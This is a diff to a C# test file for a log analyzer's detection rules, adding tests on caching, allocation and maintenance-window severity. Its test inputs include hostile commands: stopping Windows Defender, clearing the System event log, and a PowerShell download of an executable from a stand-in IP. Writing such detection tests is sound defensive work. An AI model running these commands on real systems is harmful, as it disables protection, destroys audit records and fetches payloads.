@@ -17,6 +17,7 @@ namespace LogAnalyzer.UI.Tests
     /// The rules on one event, shared by the live alerts and the session analysis: a real attack is seen however it is spelled, ordinary work raises nothing grave, and a word
     /// in a document name, a comment or a text raises nothing at all.
     /// </summary>
+    [Collection(TimedAloneCollection.Name)]
     public class EventRulesTests
     {
         private const string Sys32 = @"C:\Windows\System32\";
@@ -401,6 +402,53 @@ namespace LogAnalyzer.UI.Tests
             Assert.True(watch.Elapsed < TimeSpan.FromSeconds(6), $"{events.Length} texts took {watch.Elapsed.TotalSeconds:0.0} s");
         }
 
+        /// <summary>
+        /// The live monitoring asks three times about one event (the alert, its sentence, what it repeats): a long text is read once. Told in bytes and not in seconds, which are the same
+        /// on a busy machine: hiding the passwords of a command about which there is nothing to tell was most of its cost.
+        /// </summary>
+        [Fact]
+        public void A_long_text_is_read_once_and_its_passwords_are_hidden_only_when_it_is_shown()
+        {
+            static ParsedEvent Long() => Started(@"C:\Program Files\t\a.exe", "a.exe " + string.Concat(Enumerable.Repeat("eyJ-", 8000)));
+            static long Bytes(Action work)
+            {
+                long before = GC.GetAllocatedBytesForCurrentThread();
+                work();
+                return GC.GetAllocatedBytesForCurrentThread() - before;
+            }
+            EventRules.Judge(Long());   // what is made ready once for the whole program
+            var e = Long();
+            long first = Bytes(() => Assert.Null(EventRules.Judge(e))), again = Bytes(() => Assert.Null(EventRules.Judge(e)));
+            long shown = Bytes(() => EventFacts.Shown(EventFacts.Process(e)!.Command.Text));
+            Assert.True(again < 10_000, $"the second reading took {again} bytes, the first {first}");
+            Assert.True(shown > 0);
+
+            var stop = Started(Sys32 + "sc.exe", "sc.exe stop WinDefend " + new string('x', 9000));
+            Assert.Same(EventRules.Judge(stop), EventRules.Judge(stop));
+        }
+
+        /// <summary>What is remembered is only the last long event, as it was: another text, station, time or policy is judged again.</summary>
+        [Fact]
+        public void A_long_event_that_changed_is_judged_again()
+        {
+            var fill = new string('x', 9000);
+            var e = Started(Sys32 + "wevtutil.exe", "wevtutil cl System " + fill);
+            var first = EventRules.Judge(e)!;
+            Assert.Equal("Medium", first.Severity);
+
+            var approved = new LogMaintenancePolicy([@"LAB\ana"], [new MaintenanceWindow(T0.AddHours(-1), T0.AddHours(1))]);
+            Assert.Equal("Info", EventRules.Judge(e, approved)!.Severity);
+            Assert.Equal("High", EventRules.Judge(e, new LogMaintenancePolicy([], []))!.Severity);
+
+            e.MachineName = "LAB-PC2";
+            Assert.Contains("[LAB-PC2]", EventRules.Judge(e)!.Seen);
+            e.TimeCreated = T0.AddHours(3);
+            Assert.Equal("High", EventRules.Judge(e, approved)!.Severity);   // outside the window
+            var other = Started(Sys32 + "cmd.exe", "cmd.exe /c dir " + fill);
+            (e.Message, e.XmlData) = (other.Message, other.XmlData);
+            Assert.Null(EventRules.Judge(e));
+        }
+
         /// <summary>The name of the file is one word or one text in quotation marks, and the line can go on after a `.</summary>
         [Theory]
         [InlineData("Invoke-WebRequest -Uri http://203.0.113.7/a `\r\n  -OutFile C:\\t\\a.exe", "T1105")]
@@ -489,4 +537,8 @@ namespace LogAnalyzer.UI.Tests
             Assert.Null(EventRules.Judge(Thread(@"C:\Windows\System32\csrss.exe", "-")));
         }
     }
+
+    /// <summary>Tests with a time limit run after all the others and one at a time: the time is of the rules, not of what else the machine does. The limits stay.</summary>
+    [CollectionDefinition(Name, DisableParallelization = true)]
+    public sealed class TimedAloneCollection { public const string Name = "timed-alone"; }
 }
